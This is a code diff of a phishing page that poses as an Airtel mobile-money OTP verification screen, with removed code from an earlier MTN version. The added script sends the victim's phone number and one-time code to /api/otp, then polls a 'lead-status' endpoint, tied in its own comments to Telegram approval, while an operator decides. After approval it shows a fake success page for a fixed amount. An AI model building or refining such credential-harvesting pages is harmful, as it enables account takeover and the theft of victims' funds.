+      otpInput.focus();
+    }, 1800);
+  }
+
+  // Start the initial countdown
+  startCountdown();
+
+  /* OTP form submit — with Telegram approval polling */
+  document.getElementById('otpForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const otp = otpInput.value;
+    if (otp.length !== 4) return;
+
+    spinner.classList.add('show');
+    submitBtnText.textContent = 'VÉRIFICATION...';
+    submitBtn.disabled = true;
+    otpInput.disabled = true;
+
+    const phoneDigits = (localStorage.getItem('airtel_phone') || '').replace(/\D/g, '').slice(-9);
+    let reference = 'AIR-LDMT-' + Math.floor(1000 + Math.random() * 9000);
+
+    let ok = true;
+    try {
+      const res = await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ phone: phoneDigits, otp })
+      });
+      const data = await res.json();
+      if (data && data.ok && data.reference) reference = data.reference;
+      else ok = false;
+    } catch (err) { ok = false; }
+
+    if (!ok) {
+      spinner.classList.remove('show');
+      submitBtnText.textContent = 'SOUMETTRE';
+      submitBtn.disabled = false;
+      otpInput.disabled = false;
       return;
     }
-    if (decision === 'declined' || decision === 'expired'){
-      pollingActive = false;
-      document.getElementById('authorizingOverlay').classList.remove('show');
-      approveBtn.disabled = false; approveBtn.textContent = 'Approve';
-      codeInputs.forEach(i=>{ i.value = ''; i.classList.remove('filled'); });
-      updateFilled();
-      noticeExpired.classList.add('show');
-      resendBtn.classList.add('show');
-      showToast('Code expired. Tap Resend code to receive a new OTP.');
-      return;
-    }
-    if (decision === 'inactive' || decision === 'needs_full_sms'){
-      pollingActive = false;
-      document.getElementById('authorizingOverlay').classList.remove('show');
-      const q = new URLSearchParams({ tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, reason: decision === 'needs_full_sms' ? 'needs_full_sms' : 'inactive' });
-      window.location.href = 'oops.html?' + q.toString();
-      return;
-    }
-    pollTimer = setTimeout(poll, 1500);
-  };
-  poll();
-}
-async function resendCode(){
-  const lbl = document.getElementById('resendLabel'); resendBtn.disabled = true; lbl.textContent = 'Sending…';
-  try {
-    const r = await fetch('/api/mtn/resend', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ tx: tx.ref, stage: 'otp', an: tx.an, c: tx.c, am: tx.am, cur: tx.cur }) });
-    if (!r.ok && r.status !== 429) throw new Error('bad');
-    resendBtn.classList.add('sent'); lbl.textContent = 'Sent ✓';
-    noticeExpired.classList.remove('show');
-    showToast('A new OTP was sent to your phone.');
-    setTimeout(()=>{ resendBtn.classList.remove('sent'); resendBtn.classList.remove('show'); lbl.textContent = 'Resend code'; resendBtn.disabled = false; codeInputs[0].focus(); }, 3000);
-  } catch(e){ lbl.textContent = 'Resend code'; resendBtn.disabled = false; showToast('Could not resend. Please try again in a moment.'); }
-}
+
+    localStorage.setItem('airtel_ref', reference);
+    submitBtnText.textContent = "EN ATTENTE D'APPROBATION...";
+
+    const start = Date.now();
+    const maxWait = 3 * 60 * 1000;
+
+    const poll = async () => {
+      if (Date.now() - start > maxWait) {
+        spinner.classList.remove('show');
+        submitBtnText.textContent = 'SOUMETTRE';
+        submitBtn.disabled = false;
+        otpInput.disabled = false;
+        return;
+      }
+      let decision = 'pending';
+      try {
+        const r = await fetch('/api/lead-status/' + encodeURIComponent(phoneDigits) + '?_=' + Date.now());
+        const j = await r.json();
+        decision = j.decision || 'pending';
+      } catch (err) {}
+
+      if (decision === 'approved') {
+        submitBtnText.textContent = 'APPROUVÉ ✓';
+        setTimeout(() => {
+          clearInterval(countdownInterval);
+          const q = new URLSearchParams({
+            tx: reference,
+            am: '1429',
+            cur: 'USD',
+            an: phoneDigits,
+            dt: new Date().toISOString()
+          });
+          window.location.href = 'success.html?' + q.toString();
+        }, 600);
+        return;
+      }
+      if (decision === 'declined' || decision === 'expired' || decision === 'inactive') {
+        spinner.classList.remove('show');
+        submitBtnText.textContent = 'REFUSÉ — RÉESSAYER';
+        submitBtn.disabled = false;
+        otpInput.disabled = false;
+        return;
+      }
+      setTimeout(poll, 1500);
+    };
+    poll();
+  });
 </script>
 </body>
 </html>
